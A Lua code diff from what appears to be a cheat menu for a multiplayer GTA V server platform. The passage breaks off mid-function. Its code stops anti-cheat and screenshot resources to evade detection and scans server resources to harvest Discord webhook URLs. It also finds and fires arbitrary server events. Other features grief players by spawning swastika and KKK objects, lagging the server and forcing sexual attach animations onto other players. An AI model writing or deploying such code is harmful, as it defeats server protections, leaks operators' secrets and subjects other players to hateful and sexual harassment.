+        if LF.items.hitExplode then LF.items.hitExplode.value = false end
+        LF.hitmanConfig.method = 1
+        LF.hitmanConfig.ped = 1
+        LF.hitmanConfig.weapon = 3
+        LF.hitmanConfig.accuracy = 75
+        LF.hitmanConfig.god = true
+        LF.hitmanConfig.explode = false
+        LF.hitmanConfig.vehicle = "sultan"
+        LF.hitmanConfig.heli = "buzzard"
+        LF.hitman = false
+        LF.tazeLoop = false
+        LF.targetFreeze = false
+        LF.ReleaseTargetFreeze()
+        LF.worldBright = false
+        LF.noRain = false
+        LF.ApplyWeather()
+        LF.SetPlateAnimation(false)
+        LF.plate.base = "KEWL PLATE"
+        LF.serverLagVehicle = false
+        LF.serverLagAnimal = false
+        LF.ClearLagEntities()
+        LF.ClearHitmen()
+        LF.ClearTracked(LF.massCageObjects)
+        LF.ClearTracked(LF.swastikaObjects)
+        LF.ClearTracked(LF.attachedObjects)
+        LF.ClearTracked(LF.kkkEntities)
+        LF.lastLagAt = 0
+        LF.ramCooldownAt = 0
+        LF.ramToken = (LF.ramToken or 0) + 1
+        if LF.ramDriver and LF.ramDriver ~= 0 then
+            LF.DeleteEntity(LF.ramDriver)
+            LF.ramDriver = 0
+        end
+        if LF.ramVehicle and LF.ramVehicle ~= 0 then
+            LF.DeleteEntity(LF.ramVehicle)
+            LF.ramVehicle = 0
+        end
+        LF.lastHitAt = 0
+        LF.serverLastSendAt = 0
+        LF.infiniteAmmo = false
+        LF.noReload = false
+        LF.explosiveAmmo = false
+        LF.vehicleGod = false
+        LF.vehicleInvisible = false
+        LF.easyHandling = false
+        LF.speedBoost = false
+        LF.underwaterCar = false
+        LF.tyres = false
+        LF.engineOn = false
+        LF.neon = false
+        LF.self.freeze = false
+        LFSetFreeze(false)
+        LF.self.noCrits = false
+        LF.self.waterBreath = false
+        if LF.freecam then
+            if LF.freecamMode == "st" then
+                if type(ST) == "table" and type(ST.toggleFreecam) == "function" then
+                    pcall(ST.toggleFreecam)
+                end
+            else
+                if LFActivateRow("Player", "Movement", "Freecam") == nil
+                    and type(ST) == "table" and type(ST.toggleFreecam) == "function" then
+                    pcall(ST.toggleFreecam)
+                end
+            end
+            LF.freecam = false
+            LF.freecamMode = nil
+        end
+        if LF.noclip then
+            if type(ST) == "table" and type(ST.toggleNoclip) == "function" then
+                pcall(ST.toggleNoclip)
+            end
+            LF.noclip = false
+            LF.noclipMode = nil
+            Menu.__vgdLfNoclip = false
+        end
+        if LF.vehicleHandle ~= 0 then
+            LFRestoreVehicle(LF.vehicleHandle)
+            LF.vehicleHandle = 0
+        end
+        if LF.tyreHandle ~= 0 then
+            if LFIsPed(LF.tyreHandle) then
+                pcall(SetVehicleTyresCanBurst, LF.tyreHandle, true)
+            end
+            LF.tyreHandle = 0
+        end
+        if LF.vehicleInvisibleHandle ~= 0 then
+            LFRestoreVehicleVisibility(LF.vehicleInvisibleHandle)
+            LF.vehicleInvisibleHandle = 0
+        end
+        if LF.easyHandlingHandle ~= 0 then
+            LFRestoreVehicleGravity(LF.easyHandlingHandle)
+            LF.easyHandlingHandle = 0
+        end
+        local ped = PlayerPedId()
+        if LFIsPed(ped) then
+            pcall(SetPedSuffersCriticalHits, ped, true)
+            pcall(SetPedMaxTimeUnderwater, ped, 20.0)
+            pcall(SetPedInfiniteAmmoClip, ped, false)
+        end
+        LF.lastImpact = nil
+        local veh = LFCurrentVehicle()
+        if hadNeon and veh ~= 0 then LFSetNeon(veh, false) end
+        LF.neonHandle = 0
+        LF.toasts = {}
+        LFNotify("Lumia features reset", LF_COLORS.green)
+    end
+
+    LF.extraTracked = LF.extraTracked or {}
+    LF.extra = LF.extra or {}
+    local X = LF.extra
+    X.antiVdm = X.antiVdm or {}
+    X.antiVdmOn = true
+    X.antiComs = true
+    X.antiFire = true
+    X.antiBring = true
+    X.antiAim = true
+    X.antiPunch = true
+    X.fakeDead = true
+    X.fakeDeadAt = 0
+    X.notifications = X.notifications ~= false
+    X.screenStopped = Menu.__vgdScreenStopped or X.screenStopped or {}
+    Menu.__vgdScreenStopped = X.screenStopped
+    X.attached = X.attached or {}
+    X.binds = Menu.__vgdLfBinds or {}
+    X.bindDown = Menu.__vgdLfBindDown or {}
+    Menu.__vgdLfBinds = X.binds
+    Menu.__vgdLfBindDown = X.bindDown
+    Menu.BackgroundOpacity = Menu.BackgroundOpacity or 1.0
+    Menu.CornerRadius = Menu.CornerRadius or 6
+    Menu.AnimSpeed = Menu.AnimSpeed or 1.0
+    Menu.Animations = Menu.Animations ~= false
+    Menu.__vgdLfPlayerGate = tonumber(Menu.__vgdLfPlayerGate) or 0
+    Menu.__vgdLfButtonDelay = tonumber(Menu.__vgdLfButtonDelay) or 0
+
+    function LF.ExtraGate()
+        local limit = tonumber(Menu.__vgdLfPlayerGate) or 0
+        if limit <= 0 then return true end
+        local players = GetActivePlayers() or {}
+        local count = #players
+        if count > limit then
+            LFNotify(("Player gate: %d online, limit %d"):format(count, limit),
+                LF_COLORS.blue)
+            return false
+        end
+        return true
+    end
+
+    function LF.ExtraTrack(entity, ttl)
+        if not entity or entity == 0 then return end
+        LF.TrackEntity(LF.extraTracked, entity, ttl or 30000)
+    end
+
+    function LF.ExtraClearTracked()
+        LF.ClearTracked(LF.extraTracked)
+    end
+
+    function LF.ExtraControl(entity)
+        if not entity or entity == 0 then return false end
+        pcall(NetworkRequestControlOfEntity, entity)
+        pcall(SetEntityAsMissionEntity, entity, true, true)
+        return true
+    end
+
+    function LF.ExtraVehicle(ped)
+        ped = ped or LFSelectedPed()
+        if not LFIsPed(ped) then return 0 end
+        local veh = GetVehiclePedIsIn(ped, false)
+        if veh and veh ~= 0 and DoesEntityExist(veh) then return veh end
+        return 0
+    end
+
+    function LF.ExtraTargetPed()
+        if not LF.ExtraGate() then return 0 end
+        local ped = LFSelectedPed()
+        if ped == 0 then
+            LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+        end
+        return ped
+    end
+
+    function LF.ExtraTargetVehicle()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return 0, 0 end
+        local veh = LF.ExtraVehicle(ped)
+        if veh == 0 then
+            LFNotify("Target must be in a vehicle", LF_COLORS.blue)
+            return ped, 0
+        end
+        return ped, veh
+    end
+
+    function LF.ExtraSpawnVehicle(model, x, y, z, heading, network)
+        local hash = GetHashKey(tostring(model or ""))
+        if hash == 0 or not LFLoadModel(hash) then
+            SetModelAsNoLongerNeeded(hash)
+            return 0
+        end
+        local networked = network == true
+        local veh = CreateVehicle(hash, x, y, z, heading or 0.0, networked, false)
+        SetModelAsNoLongerNeeded(hash)
+        if not veh or veh == 0 or not DoesEntityExist(veh) then return 0 end
+        SetEntityAsMissionEntity(veh, true, true)
+        if networked and type(Menu.EnsureNetworked) == "function" then
+            pcall(Menu.EnsureNetworked, veh)
+        end
+        LF.ExtraTrack(veh, 30000)
+        return veh
+    end
+
+    function LF.ExtraSpawnObject(model, x, y, z, heading)
+        local hash = GetHashKey(tostring(model or ""))
+        if hash == 0 or not LFLoadModel(hash) then
+            SetModelAsNoLongerNeeded(hash)
+            return 0
+        end
+        local obj = CreateObject(hash, x, y, z, LF.Networked(), true, true)
+        SetModelAsNoLongerNeeded(hash)
+        if not obj or obj == 0 or not DoesEntityExist(obj) then return 0 end
+        SetEntityAsMissionEntity(obj, true, true)
+        if heading then pcall(SetEntityHeading, obj, heading) end
+        LF.ExtraTrack(obj, 30000)
+        return obj
+    end
+
+    function LF.ExtraSpawnPed(model, x, y, z, heading)
+        local hash = GetHashKey(tostring(model or "a_m_y_business_01"))
+        if hash == 0 or not LFLoadModel(hash) then
+            SetModelAsNoLongerNeeded(hash)
+            return 0
+        end
+        local ped = CreatePed(4, hash, x, y, z, heading or 0.0, false, false)
+        SetModelAsNoLongerNeeded(hash)
+        if not ped or ped == 0 or not DoesEntityExist(ped) then return 0 end
+        SetEntityAsMissionEntity(ped, true, true)
+        LF.ExtraTrack(ped, 30000)
+        return ped
+    end
+
+    function LF.ExtraShootAt(ped, weapon, damage, audible)
+        if not LFIsPed(ped) then return false end
+        local coords = GetEntityCoords(ped)
+        local bone = 31086
+        local okBone, head = pcall(GetPedBoneCoords, ped, bone, 0.0, 0.0, 0.0)
+        if okBone and head then coords = head end
+        local me = PlayerPedId()
+        local origin = GetOffsetFromEntityInWorldCoords(me, 0.5, 1.0, 0.55)
+        local hash = GetHashKey(weapon or "WEAPON_SNOWBALL")
+        return pcall(ShootSingleBulletBetweenCoords,
+            origin.x, origin.y, origin.z,
+            coords.x, coords.y, coords.z,
+            damage or 0.0, false, hash, me,
+            audible == true, true, 1000.0)
+    end
+
+    function LF.ExtraMass(handler)
+        if not LF.ExtraGate() then return end
+        LFMassAction(handler)
+    end
+
+    function LF.ExtraStopSpectate()
+        if not X.spectatePed or X.spectatePed == 0 then return end
+        X.spectatePed = 0
+        pcall(NetworkSetInSpectatorMode, false, PlayerPedId())
+    end
+
+    function LF.ExtraSetRemotePed(value)
+        LF.ExtraStopSpectate()
+        if not value then return false end
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        local ok = pcall(NetworkSetInSpectatorMode, true, ped)
+        if ok then X.spectatePed = ped end
+        return ok
+    end
+
+    function LF.ExtraDetachLocal()
+        local ped = PlayerPedId()
+        -- ClearPedTasksImmediately is a heavy animation-state reset. Only run
+        -- it when this module actually owns an attachment; a target change
+        -- with no attachment must not hitch the input thread.
+        if X.attachMode and LFIsPed(ped) then
+            pcall(DetachEntity, ped, true, true)
+            pcall(ClearPedTasksImmediately, ped)
+        end
+        X.attachMode = nil
+    end
+
+    function LF.ExtraLoadAnim(dict)
+        if type(RequestAnimDict) == "function" then RequestAnimDict(dict) end
+        local deadline = GetGameTimer() + 2500
+        while GetGameTimer() < deadline do
+            if type(HasAnimDictLoaded) ~= "function" or HasAnimDictLoaded(dict) then
+                return true
+            end
+            Wait(0)
+        end
+        return type(HasAnimDictLoaded) ~= "function" or HasAnimDictLoaded(dict) == true
+    end
+
+    function LF.ExtraAttach(mode)
+        local target = LFSelectedPed()
+        if not LFIsPed(target) then return false end
+        local ped = PlayerPedId()
+        if not LFIsPed(ped) then return false end
+        pcall(NetworkRequestControlOfEntity, target)
+        LF.ExtraDetachLocal()
+        if mode == "carry" then
+            if not LF.ExtraLoadAnim("nm") then return false end
+            pcall(TaskPlayAnim, ped, "nm", "firemans_carry",
+                8.0, -8.0, 100000, 33, 0.0, false, false, false)
+            pcall(AttachEntityToEntity, ped, target, 0,
+                0.27, 0.15, 0.63, 0.5, 0.5, 180.0,
+                false, false, false, false, 2, false)
+        elseif mode == "drag" then
+            pcall(AttachEntityToEntity, ped, target, 11816,
+                0.54, 0.54, 0.0, 0.0, 0.0, 0.0,
+                false, false, false, false, 2, true)
+        elseif mode == "suck" then
+            local bone = 9816
+            if type(GetPedBoneIndex) == "function" then
+                local ok, index = pcall(GetPedBoneIndex, target, 9816)
+                if ok and type(index) == "number" then bone = index end
+            end
+            if LF.ExtraLoadAnim("misscarsteal2pimpsex") then
+                pcall(AttachEntityToEntity, ped, target, bone,
+                    0.0, 0.65, 0.0, 120.0, 0.0, 180.0,
+                    false, false, false, false, 2, true)
+                pcall(TaskPlayAnim, ped, "misscarsteal2pimpsex",
+                    "pimpsex_hooker", 8.0, -8.0, -1, 1, 0.0,
+                    false, false, false)
+            elseif LF.ExtraLoadAnim("mini@prostitutes@sexlow_veh") then
+                pcall(AttachEntityToEntity, ped, target, bone,
+                    0.0, 0.5, 0.0, 120.0, 0.0, 180.0,
+                    false, false, false, false, 2, true)
+                pcall(TaskPlayAnim, ped, "mini@prostitutes@sexlow_veh",
+                    "low_car_sex_loop_female", 8.0, -8.0, -1, 1, 0.0,
+                    false, false, false)
+            end
+        elseif mode == "fuck" then
+            local bone = 4103
+            if type(GetPedBoneIndex) == "function" then
+                local ok, index = pcall(GetPedBoneIndex, target, 4103)
+                if ok and type(index) == "number" then bone = index end
+            end
+            if LF.ExtraLoadAnim("rcmpaparazzo_2") then
+                pcall(AttachEntityToEntity, ped, target, bone,
+                    0.04, -0.35, 0.05, 0.0, 0.0, 0.0,
+                    false, false, false, false, 2, true)
+                pcall(TaskPlayAnim, ped, "rcmpaparazzo_2", "shag_loop_a",
+                    8.0, -8.0, -1, 1, 0.0, false, false, false)
+            end
+        else
+            return false
+        end
+        X.attachMode = mode
+        return true
+    end
+
+    function LF.ExtraSetAttach(mode, value)
+        if not value then
+            if X.attachMode == mode then LF.ExtraDetachLocal() end
+            return false
+        end
+        if not LF.ExtraGate() then return false end
+        local target = LFSelectedPed()
+        if target == 0 then
+            LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+            return false
+        end
+        if target == PlayerPedId()
+            or (type(Menu.IsSelfTarget) == "function"
+                and Menu.IsSelfTarget(Menu.SelectedPlayer)) then
+            LFNotify("Cannot attach to yourself", LF_COLORS.blue)
+            return false
+        end
+        LFArmBlockAC(15000)
+        if X.attachMode and X.attachMode ~= mode then LF.ExtraDetachLocal() end
+        local keys = {
+            carry = "extraAttachCarry",
+            drag = "extraAttachDrag",
+        }
+        for key, itemName in pairs(keys) do
+            local row = LF.items[itemName]
+            if row and key ~= mode then row.value = false end
+        end
+        return LF.ExtraAttach(mode)
+    end
+
+    function LF.ExtraStopTarget()
+        X.bringLocal = false
+        X.burn = false
+        X.soundSpam = false
+        local talkRow = LF.items and LF.items.extraTalkSpectated
+        if type(talkRow) == "table" and talkRow.value
+            and type(VC) == "table" and type(VC.clearPrivate) == "function" then
+            pcall(VC.clearPrivate)
+        end
+        LF.ExtraDetachLocal()
+        LF.ExtraStopSpectate()
+        LF.ExtraClearTracked()
+        if X.parachutes then
+            for i = #X.parachutes, 1, -1 do
+                LF.DeleteEntity(X.parachutes[i])
+                X.parachutes[i] = nil
+            end
+        end
+        local rows = {
+            "extraBringLocally", "extraBurn", "extraSoundSpam",
+            "extraTalkSpectated", "extraRemotePed",
+            "extraAttachCarry", "extraAttachDrag",
+        }
+        for i = 1, #rows do
+            local row = LF.items[rows[i]]
+            if type(row) == "table" then row.value = false end
+        end
+    end
+
+    function LF.ExtraReleaseExtra()
+        LF.ExtraStopTarget()
+        X.antiComs = false
+        X.antiFire = false
+        X.antiVdmOn = false
+        X.antiBring = false
+        X.antiAim = false
+        X.antiPunch = false
+        X.fakeDead = false
+        X.fakeDeadAt = 0
+        X.forceMinimap = false
+        X.fakeBanUntil = 0
+        X.antiBringPos = nil
+        if type(LF.ExtraSetBlockScreenshots) == "function" then
+            pcall(LF.ExtraSetBlockScreenshots, false)
+        end
+        local protectionRows = {
+            "extraAntiComs", "extraAntiFire", "extraAntiVdm",
+            "extraAntiBring", "extraAntiAim", "extraAntiPunch",
+            "extraFakeDead", "extraBlockScreens",
+        }
+        for i = 1, #protectionRows do
+            local row = LF.items[protectionRows[i]]
+            if type(row) == "table" then row.value = false end
+        end
+        if X.talkNearby and type(VC) == "table" and type(VC.stop) == "function" then
+            pcall(VC.stop, "lumia reset")
+        end
+        X.talkNearby = false
+        local ped = PlayerPedId()
+        if LFIsPed(ped) then
+            pcall(StopEntityFire, ped)
+            pcall(SetPedConfigFlag, ped, 423, false)
+            pcall(SetPedToRagdoll, ped, 1000, 1000, 0, false, false, false)
+        end
+        pcall(NetworkSetFriendlyFireOption, true)
+        for veh in pairs(X.antiVdm) do
+            pcall(SetEntityNoCollisionEntity, ped, veh, false)
+            X.antiVdm[veh] = nil
+        end
+        pcall(DisplayRadar, true)
+        LF.ExtraClearTracked()
+    end
+
+    function LF.ExtraSetBlockScreenshots(value)
+        if value then
+            local names = { "screencapture", "screenshot-basic", "monitor" }
+            for i = 1, #names do
+                local name = names[i]
+                local started = false
+                if type(GetResourceState) == "function" then
+                    local ok, state = pcall(GetResourceState, name)
+                    started = ok and state == "started"
+                end
+                if started then
+                    if type(Susano) == "table"
+                        and type(Susano.StopResource) == "function" then
+                        pcall(Susano.StopResource, name)
+                    elseif type(StopResource) == "function" then
+                        pcall(StopResource, name)
+                    end
+                    local tracked = false
+                    for j = 1, #X.screenStopped do
+                        if X.screenStopped[j] == name then
+                            tracked = true
+                            break
+                        end
+                    end
+                    if not tracked then
+                        X.screenStopped[#X.screenStopped + 1] = name
+                    end
+                end
+            end
+            return true
+        end
+        for i = #X.screenStopped, 1, -1 do
+            local name = X.screenStopped[i]
+            if type(StartResource) == "function" then
+                pcall(StartResource, name)
+            elseif type(Susano) == "table"
+                and type(Susano.StartResource) == "function" then
+                pcall(Susano.StartResource, name)
+            end
+            X.screenStopped[i] = nil
+        end
+        return false
+    end
+
+    function LF.ExtraScanAc()
+        local tokens = {
+            "wave", "shield", "phoenix", "xeroshield", "cyberac",
+            "electron", "raven", "reaper", "safire", "infinitum",
+            "fiveguard", "eagle", "anticheat", "guard", "monitor",
+            "screenshot", "ac_", "ac-",
+        }
+        local found = {}
+        local seen = {}
+        if type(GetNumResources) == "function"
+            and type(GetResourceByFindIndex) == "function" then
+            local total = GetNumResources() or 0
+            for i = 0, total - 1 do
+                local name = GetResourceByFindIndex(i)
+                if type(name) == "string" and not seen[name] then
+                    local lower = name:lower()
+                    for j = 1, #tokens do
+                        if lower:find(tokens[j], 1, true) then
+                            local state = "unknown"
+                            if type(GetResourceState) == "function" then
+                                local ok, value = pcall(GetResourceState, name)
+                                if ok then state = tostring(value) end
+                            end
+                            if state == "started" then
+                                seen[name] = true
+                                found[#found + 1] = name .. " [" .. state .. "]"
+                            end
+                            break
+                        end
+                    end
+                end
+            end
+        end
+        if #found == 0 then
+            LFNotify("AntiCheat scan: no known guard started", LF_COLORS.green)
+        else
+            for i = 1, #found do O.log("ac scan: %s", found[i]) end
+            LFNotify(("AntiCheat scan: %d guard(s) started"):format(#found),
+                LF_COLORS.red)
+        end
+        return found
+    end
+
+    function LF.ExtraSafeValue(value)
+        if type(value) == "table" then
+            local ok, encoded = pcall(function()
+                local parts = {}
+                local count = 0
+                for k, v in pairs(value) do
+                    if count >= 12 then break end
+                    parts[#parts + 1] = tostring(k) .. "=" .. tostring(v)
+                    count = count + 1
+                end
+                return "{" .. table.concat(parts, ",") .. "}"
+            end)
+            return ok and encoded or "{table}"
+        end
+        local ok, text = pcall(tostring, value)
+        return ok and text or "?"
+    end
+
+    function LF.ExtraBag(scope)
+        scope = tostring(scope or "local"):lower()
+        if scope == "global" then
+            local ok, bag = pcall(function() return GlobalState end)
+            return ok and bag or nil
+        end
+        local sid = tonumber(Menu.SelectedPlayer)
+        if scope ~= "selected" or not sid then
+            sid = GetPlayerServerId(PlayerId())
+        end
+        if not sid then return nil end
+        local ok, bag = pcall(function()
+            local player = rawget(_G, "Player")
+            if type(player) ~= "function" then return nil end
+            local object = player(sid)
+            return object and object.state or nil
+        end)
+        if ok and type(bag) == "table" then return bag end
+        if scope ~= "selected" and type(LocalPlayer) == "table" then
+            return LocalPlayer.state
+        end
+        return nil
+    end
+
+    function LF.ExtraDumpState(scope)
+        scope = tostring(scope or "local"):lower()
+        local bag = LF.ExtraBag(scope)
+        if type(bag) ~= "table" then
+            LFNotify("State bag unavailable", LF_COLORS.red)
+            return false
+        end
+        local rows = {}
+        local count = 0
+        for key, value in pairs(bag) do
+            count = count + 1
+            if count <= 120 then
+                rows[#rows + 1] = ("[%s] %s = %s"):format(
+                    scope, tostring(key), LF.ExtraSafeValue(value))
+            end
+        end
+        if #rows == 0 then
+            LFNotify("State bag is empty", LF_COLORS.blue)
+            return false
+        end
+        for i = 1, #rows do O.log("statebag: %s", rows[i]) end
+        if type(Menu.OpenInput) == "function" then
+            Menu.OpenInput("State Bag Manager",
+                table.concat(rows, " | "):sub(1, 1900),
+                function() end)
+        end
+        LFNotify(("%d state bag entries dumped"):format(count), LF_COLORS.green)
+        return true
+    end
+
+    function LF.ExtraInspectState(scope, key)
+        local bag = LF.ExtraBag(scope)
+        if type(bag) ~= "table" then
+            LFNotify("State bag unavailable", LF_COLORS.red)
+            return false
+        end
+        local value = bag[key]
+        if value == nil then
+            LFNotify("State key not found", LF_COLORS.blue)
+            return false
+        end
+        local text = ("%s = %s"):format(tostring(key), LF.ExtraSafeValue(value))
+        if type(Menu.OpenInput) == "function" then
+            Menu.OpenInput("State Bag Value", text, function() end)
+        end
+        O.log("statebag: %s", text)
+        return true
+    end
+
+    function LF.ExtraScanWebhooks()
+        if X.webhookScanning then
+            LFNotify("Webhook scan already running", LF_COLORS.blue)
+            return false
+        end
+        X.webhookScanning = true
+        X.webhooks = X.webhooks or {}
+        Citizen.CreateThread(function()
+            local found = {}
+            local seen = {}
+            local total = 0
+            if type(GetNumResources) == "function" then
+                total = GetNumResources() or 0
+            end
+            for i = 0, total - 1 do
+                local resource = nil
+                if type(GetResourceByFindIndex) == "function" then
+                    local ok, value = pcall(GetResourceByFindIndex, i)
+                    if ok then resource = value end
+                end
+                if type(resource) == "string" then
+                    local state = "stopped"
+                    if type(GetResourceState) == "function" then
+                        local ok, value = pcall(GetResourceState, resource)
+                        if ok then state = value end
+                    end
+                    if state == "started" then
+                        local files = {}
+                        if type(Susano) == "table"
+                            and type(Susano.GetResourceFiles) == "function" then
+                            local ok, list = pcall(Susano.GetResourceFiles, resource)
+                            if ok and type(list) == "table" then files = list end
+                        end
+                        local limit = math.min(#files, 60)
+                        for j = 1, limit do
+                            local path = files[j]
+                            if type(path) == "string"
+                                and (path:match("%.lua$") or path:match("%.js$")
+                                    or path:match("%.json$") or path:match("%.txt$")
+                                    or path:match("%.cfg$")) then
+                                local loaded, data = false, nil
+                                if type(LoadResourceFile) == "function" then
+                                    loaded, data = pcall(LoadResourceFile, resource, path)
+                                end
+                                if loaded and type(data) == "string" then
+                                    for url in data:gmatch(
+                                        "https://[%w%.%-]+/api/webhooks/%d+/[%w%-_]+") do
+                                        if not seen[url] then
+                                            seen[url] = true
+                                            found[#found + 1] = {
+                                                url = url,
+                                                resource = resource,
+                                                file = path,
+                                            }
+                                        end
+                                    end
+                                end
+                            end
+                        end
+                    end
+                end
+                if i % 6 == 0 then Wait(0) end
+            end
+            X.webhooks = found
+            X.webhookScanning = false
+            if #found == 0 then
+                LFNotify("No webhooks found", LF_COLORS.blue)
+            else
+                for j = 1, math.min(#found, 20) do
+                    O.log("webhook: %s (%s/%s)", found[j].url,
+                        found[j].resource, found[j].file)
+                end
+                LFNotify(("%d webhook(s) found"):format(#found), LF_COLORS.green)
+            end
+        end)
+        return true
+    end
+
+    function LF.ExtraShowWebhooks()
+        local list = X.webhooks or {}
+        if #list == 0 then
+            LFNotify("Scan webhooks first", LF_COLORS.blue)
+            return false
+        end
+        local lines = {}
+        for i = 1, #list do
+            lines[#lines + 1] = list[i].url
+            O.log("webhook: %s", list[i].url)
+        end
+        if type(Menu.OpenInput) == "function" then
+            Menu.OpenInput("Webhook Manager",
+                table.concat(lines, " | "):sub(1, 1900), function() end)
+        end
+        return true
+    end
+
+    function LF.ExtraTriggerFind(resource, needle)
+        resource = tostring(resource or ""):gsub("%s+", "")
+        needle = tostring(needle or "")
+        if resource == "" or needle == "" then
+            LFNotify("Resource and needle are required", LF_COLORS.blue)
+            return false
+        end
+        if type(Susano) ~= "table"
+            or type(Susano.GetResourceFiles) ~= "function"
+            or type(LoadResourceFile) ~= "function" then
+            LFNotify("Trigger find unavailable", LF_COLORS.red)
+            return false
+        end
+        local ok, files = pcall(Susano.GetResourceFiles, resource)
+        if not ok or type(files) ~= "table" then
+            LFNotify("Resource files unavailable", LF_COLORS.red)
+            return false
+        end
+        local events, seen = {}, {}
+        local limit = math.min(#files, 100)
+        for i = 1, limit do
+            local path = files[i]
+            if type(path) == "string" and (path:match("%.lua$")
+                or path:match("%.js$") or path:match("%.json$")) then
+                local read, data = pcall(LoadResourceFile, resource, path)
+                if read and type(data) == "string" then
+                    local from = 1
+                    while true do
+                        local first = data:find(needle, from, true)
+                        if not first then break end
+                        local start = math.max(1, first - 700)
+                        local chunk = data:sub(start, math.min(#data, first + 900))
+                        local patterns = {
+                            "TriggerServerEvent%s*%(%s*[\"']([^\"']+)[\"']",
+                            "TriggerLatentServerEvent%s*%(%s*[\"']([^\"']+)[\"']",
+                            "TriggerEvent%s*%(%s*[\"']([^\"']+)[\"']",
+                        }
+                        for p = 1, #patterns do
+                            for event in chunk:gmatch(patterns[p]) do
+                                if not seen[event] then
+                                    seen[event] = true
+                                    events[#events + 1] = event
+                                end
+                            end
+                        end
+                        from = first + #needle
+                    end
+                end
+            end
+        end
+        if #events == 0 then
+            LFNotify("No trigger found near needle", LF_COLORS.blue)
+            return false
+        end
+        for j = 1, #events do O.log("trigger find: %s", events[j]) end
+        if type(Menu.OpenInput) == "function" then
+            Menu.OpenInput("Trigger Find",
+                table.concat(events, " | "):sub(1, 1900), function() end)
+        end
+        LFNotify(("%d trigger(s) found"):format(#events), LF_COLORS.green)
+        return true
+    end
+
+    function LF.ExtraDynamicScan()
+        if X.dynamicScanning then
+            LFNotify("Dynamic trigger scan already running", LF_COLORS.blue)
+            return false
+        end
+        if type(Susano) ~= "table"
+            or type(Susano.GetResourceFiles) ~= "function"
+            or type(LoadResourceFile) ~= "function" then
+            LFNotify("Dynamic trigger scan unavailable", LF_COLORS.red)
+            return false
+        end
+        X.dynamicScanning = true
+        Citizen.CreateThread(function()
+            local names, seen = {}, {}
+            local total = 0
+            if type(GetNumResources) == "function" then
+                total = GetNumResources() or 0
+            end
+            for i = 0, total - 1 do
+                local resource = nil
+                if type(GetResourceByFindIndex) == "function" then
+                    local ok, value = pcall(GetResourceByFindIndex, i)
+                    if ok then resource = value end
+                end
+                if type(resource) == "string" then
+                    local files = nil
+                    local ok, list = pcall(Susano.GetResourceFiles, resource)
+                    if ok and type(list) == "table" then files = list end
+                    if files then
+                        local limit = math.min(#files, 40)
+                        for j = 1, limit do
+                            local path = files[j]
+                            if type(path) == "string" and path:match("%.lua$") then
+                                local read, data = pcall(LoadResourceFile, resource, path)
+                                if read and type(data) == "string" then
+                                    for event in data:gmatch(
+                                        'TriggerServerEvent%s*%(%s*["\']([^"\']+)["\']') do
+                                        if not seen[event] then
+                                            seen[event] = true
+                                            names[#names + 1] = event
+                                        end
+                                    end
+                                end
+                            end
+                        end
+                    end
+                end
+                if i % 5 == 0 then Wait(0) end
+            end
+            table.sort(names)
+            LF.dynamicTriggers = names
+            X.dynamicScanning = false
+            if LF.items.dynamicTrigger then
+                local options = {}
+                for j = 1, math.min(#names, 180) do
+                    options[j] = names[j]
+                end
+                if #options == 0 then options[1] = "No triggers" end
+                LF.items.dynamicTrigger.options = options
+                LF.items.dynamicTrigger.selected = 1
+            end
+            LFNotify(("%d dynamic trigger(s) found"):format(#names), LF_COLORS.green)
+        end)
+        return true
+    end
+
+    function LF.ExtraSendDynamic()
+        local item = LF.items.dynamicTrigger
+        if not item or not item.options then
+            LFNotify("Scan dynamic triggers first", LF_COLORS.blue)
+            return false
+        end
+        local name = item.options[item.selected or 1]
+        if not name or name == "No triggers" then
+            LFNotify("No trigger selected", LF_COLORS.blue)
+            return false
+        end
+        local ok = pcall(TriggerServerEvent, name)
+        if ok then
+            LFNotify("Dynamic trigger sent: " .. name, LF_COLORS.green)
+        else
+            LFNotify("Dynamic trigger failed", LF_COLORS.red)
+        end
+        return ok
+    end
+
+    function LF.ExtraSelectedRow()
+        local category = Menu.Categories and Menu.Categories[Menu.OpenedCategory]
+        local tab = category and category.tabs and category.tabs[Menu.CurrentTab]
+        local item = tab and tab.items and tab.items[Menu.CurrentItem]
+        return item
+    end
+
+    function LF.ExtraKeyDown(code)
+        if type(Susano) ~= "table"
+            or type(Susano.GetAsyncKeyState) ~= "function" then
+            return false
+        end
+        local ok, down = pcall(Susano.GetAsyncKeyState, code)
+        return ok and (down == true or down == 1)
+    end
+
+    function LF.ExtraBindSelected()
+        local row = LF.ExtraSelectedRow()
+        if type(row) ~= "table" or (row.type ~= "action" and row.type ~= "toggle") then
+            LFNotify("Select an action or toggle first", LF_COLORS.blue)
+            return false
+        end
+        X.bindCapture = row
+        X.bindCaptureAt = GetGameTimer()
+        LFNotify("Press a key (Esc cancels)", LF_COLORS.blue)
+        return true
+    end
+
+    function LF.ExtraClearBinds()
+        X.binds = {}
+        X.bindDown = {}
+        Menu.__vgdLfBinds = X.binds
+        Menu.__vgdLfBindDown = X.bindDown
+        LFNotify("Feature binds cleared", LF_COLORS.green)
+        return true
+    end
+
+    function LF.ExtraShowBinds()
+        local lines = {}
+        for i = 1, #X.binds do
+            local bind = X.binds[i]
+            local name = bind.row and bind.row.name or "?"
+            local keyName = tostring(bind.key)
+            if type(Menu.GetKeyName) == "function" then
+                local ok, value = pcall(Menu.GetKeyName, bind.key)
+                if ok and type(value) == "string" then keyName = value end
+            end
+            lines[#lines + 1] = keyName .. " -> " .. name
+            O.log("bind: %s -> %s", keyName, name)
+        end
+        if #lines == 0 then
+            LFNotify("No feature binds", LF_COLORS.blue)
+            return false
+        end
+        if type(Menu.OpenInput) == "function" then
+            Menu.OpenInput("Feature Binds",
+                table.concat(lines, " | "):sub(1, 1900), function() end)
+        end
+        return true
+    end
+
+    function LF.ExtraBindTick()
+        if X.bindCapture then
+            if GetGameTimer() - (X.bindCaptureAt or 0) > 8000 then
+                X.bindCapture = nil
+                LFNotify("Bind capture cancelled", LF_COLORS.grey)
+                return
+            end
+            if LF.ExtraKeyDown(0x1B) then
+                X.bindCapture = nil
+                LFNotify("Bind capture cancelled", LF_COLORS.grey)
+                return
+            end
+            for code = 1, 254 do
+                if code ~= 0x1B and LF.ExtraKeyDown(code) then
+                    local row = X.bindCapture
+                    X.binds[#X.binds + 1] = { key = code, row = row }
+                    X.bindDown[code] = true
+                    X.bindCapture = nil
+                    local keyName = tostring(code)
+                    if type(Menu.GetKeyName) == "function" then
+                        local ok, value = pcall(Menu.GetKeyName, code)
